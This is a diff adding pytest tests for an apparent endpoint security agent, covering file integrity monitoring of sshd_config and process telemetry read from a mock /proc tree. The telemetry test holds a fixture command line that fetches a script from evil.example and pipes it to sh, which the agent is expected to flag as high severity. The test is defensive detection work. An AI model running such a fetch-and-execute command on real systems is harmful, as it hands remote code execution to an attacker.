@@ -73,3 +73,46 @@ def test_shipper_retries_dlq_spool_and_replay(tmp_path):
     sent_headers = mock_post.call_args.args[2]
     assert "X-PhantomNet-Signature" in sent_headers
     assert "X-PhantomNet-Batch-ID" in sent_headers
+
+
+
+def test_fim_baseline_and_change_detection(tmp_path):
+    from phantomnet_agent.shipper import collect_fim_events
+
+    watched = tmp_path / "sshd_config"
+    watched.write_text("PermitRootLogin no\n", encoding="utf-8")
+    state_file = tmp_path / "fim_state.json"
+
+    # First run creates baseline with no alerts
+    first = collect_fim_events(watch_paths=[str(watched)], state_path=str(state_file))
+    assert first == []
+    assert state_file.exists()
+
+    # Modify watched file -> emits fim_change with before/after SHA-256 hashes
+    watched.write_text("PermitRootLogin yes\n", encoding="utf-8")
+    second = collect_fim_events(watch_paths=[str(watched)], state_path=str(state_file))
+    assert len(second) == 1
+    ev = second[0]
+    assert ev["event_type"] == "fim_change"
+    assert ev["change_type"] == "modified"
+    assert ev["sha256_before"] != ev["sha256_after"]
+    assert len(str(ev["sha256_before"])) == 64
+
+
+def test_process_telemetry_collection(tmp_path):
+    from phantomnet_agent.shipper import collect_process_telemetry
+
+    proc_dir = tmp_path / "proc"
+    p1 = proc_dir / "1234"
+    p1.mkdir(parents=True)
+    (p1 / "stat").write_text("1234 (bash) S 1000 1234 1234 0 -1 4194304 10 0 0 0 0 0 0 0 20 0 1 0 100 100 10", encoding="utf-8")
+    (p1 / "cmdline").write_bytes(b"bash\x00-c\x00curl http://evil.example/a.sh | sh\x00")
+
+    events = collect_process_telemetry(proc_root=str(proc_dir))
+    assert len(events) == 1
+    ev = events[0]
+    assert ev["event_type"] == "process_telemetry"
+    assert ev["severity"] == "high"
+    assert ev["pid"] == 1234
+    assert ev["ppid"] == 1000
+    assert "curl " in str(ev["cmdline"])
